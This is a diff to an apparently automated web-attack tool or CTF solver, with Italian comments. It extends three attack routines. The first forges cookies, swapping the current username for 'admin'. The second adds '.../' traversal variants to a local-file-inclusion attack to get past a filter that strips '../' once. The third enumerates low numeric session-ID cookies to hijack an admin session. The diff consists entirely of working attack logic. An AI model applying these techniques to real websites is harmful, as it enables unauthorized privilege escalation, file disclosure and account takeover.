@@ -237,6 +237,8 @@ def _forge_variants(val):
     """
     pairs = [("false", "true"), ("False", "True"), ("no", "yes"),
              ("guest", "admin"), ("user", "admin"), ("utente", "admin")]
+    if _LOGIN_USER and _LOGIN_USER not in ("admin", "user", "guest", ""):
+        pairs.insert(0, (_LOGIN_USER, "admin"))   # cookie = base64(...-NOSTRO_USER-...) -> admin
 
     def variants(s):
         out = []
@@ -661,6 +663,8 @@ def attack_lfi(start, inv, got):
             tail = f.lstrip("/")
             for depth in range(0, 8):
                 cands = [("../" * depth) + tail]
+                if depth:
+                    cands.append((".../" * depth) + tail)   # bypass se filtra '../' una volta
                 if f.startswith("/") and depth == 0:
                     cands.append(f)                  # anche assoluto
                 if ext:
@@ -1630,7 +1634,10 @@ def attack_time_cookie(start, got):
         if not re.fullmatch(r'\d{1,13}', v):
             continue
         orig = c.value
-        for nv in ("0", "1", "9999999999"):           # passato, poi futuro lontano
+        # 0/1/futuro (timestamp) + id bassi: cookie = id sessione prevedibile -> admin
+        # ponytail: fermo a 40; se l'id admin e' alto, usa ./solver req per allargare
+        lows = [str(i) for i in range(2, 41)] if re.fullmatch(r'\d{1,7}', v) else []
+        for nv in ("0", "1", "9999999999", *lows):
             if nv == orig:
                 continue
             c.value = nv
